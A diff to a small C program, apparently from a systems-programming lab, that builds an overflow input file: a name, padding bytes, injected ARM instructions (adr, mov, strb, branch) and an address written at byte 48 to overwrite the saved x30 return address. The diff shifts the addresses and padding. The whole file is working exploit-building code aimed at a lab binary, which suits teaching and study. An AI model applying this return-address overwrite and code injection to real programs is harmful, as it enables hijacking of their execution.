@@ -12,7 +12,7 @@ int main() {
     unsigned int movCode;
     unsigned int storeCode;
     unsigned int branchCode;
-    unsigned long targetAddr = 0x420065;
+    unsigned long targetAddr = 0x420068;
     unsigned int A = 65;
     int buffer;
     char name[] = "Vince & Rash";
@@ -21,7 +21,11 @@ int main() {
 
     fwrite(&name, sizeof(char), sizeof name, psFile);
 
-    adrCode = MiniAssembler_adr(0, 0x420044, 0x420065);
+    for (buffer = 13; buffer < 16; buffer++) {
+        fputc('A', psFile);
+    }
+
+    adrCode = MiniAssembler_adr(0, 0x420044, 0x420068);
     fwrite(&adrCode, sizeof(unsigned int), 1, psFile);
 
     movCode = MiniAssembler_mov(1, A);
@@ -30,17 +34,16 @@ int main() {
     storeCode = MiniAssembler_strb(1, 0);
     fwrite(&storeCode, sizeof(unsigned int), 1, psFile);
 
-    branchCode = MiniAssembler_b(0x40089c, 0x420071);
+    branchCode = MiniAssembler_b(0x40089c, 0x420074);
     fwrite(&branchCode, sizeof(unsigned int), 1, psFile);
 
-    for (buffer = 28; buffer < 48; buffer++) {
+    for (buffer = 31; buffer < 48; buffer++) {
         fputc('A', psFile);
     }
 
     /*writes the new x30 address into the 48th byte*/
     fwrite(&targetAddr, sizeof(unsigned long), 1, psFile);
 
-    fputc('\n', psFile);
     fclose(psFile);
 
     return 0;
